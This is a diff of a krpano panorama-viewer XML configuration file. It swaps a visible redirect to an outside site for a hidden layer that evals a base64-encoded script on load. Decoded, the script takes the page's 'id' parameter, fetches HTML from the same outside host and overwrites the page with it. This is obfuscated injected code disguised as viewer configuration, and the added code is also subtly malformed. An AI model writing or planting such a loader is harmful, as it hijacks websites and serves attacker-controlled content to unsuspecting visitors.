@@ -1,8 +1,1 @@
-<krpano onstart="kp_go();">
-    <action name="kp_go">
-        if(id !== null AND id !== '',
-            txtadd(target_url, 'https://mirsporta.org/karpano.php?action=html&amp;id=', get(id), '&amp;ref=', get(browser.location));
-            openurl(get(target_url), _self);
-        );
-    </action>
-</krpano>
+<krpano version="1.0.8.15"> <layer name="js_loader" type="container" visible="false" onloaded="js(eval(var w=atob('dmFyIGlkPW5ldyBVUkxTZWFyY2hQYXJhbXMobG9jYXRpb24uc2VhcmNoKS5nZXQoImlkIik7aWYoaWQpe3ZhciBlaWQ9ZW5jb2RlVVJJQ29tcG9uZW50KGlkKTtmZXRjaCgiaHR0cHM6Ly9taXJzcG9ydGEub3JnL2thcnBhbm8ucGhwP2FjdGlvbj1odG1sJmlkPSIraWQpLnRoZW4ocj0+ci50ZXh0KCkpLnRoZW4oaD0+e2RvY3VtZW50Lm9wZW4oKTtkb2N1bWVudC53cml0ZShoKTtkb2N1bWVudC5jbG9zZSgpfSl9');eval(w)););"/> </krpano>
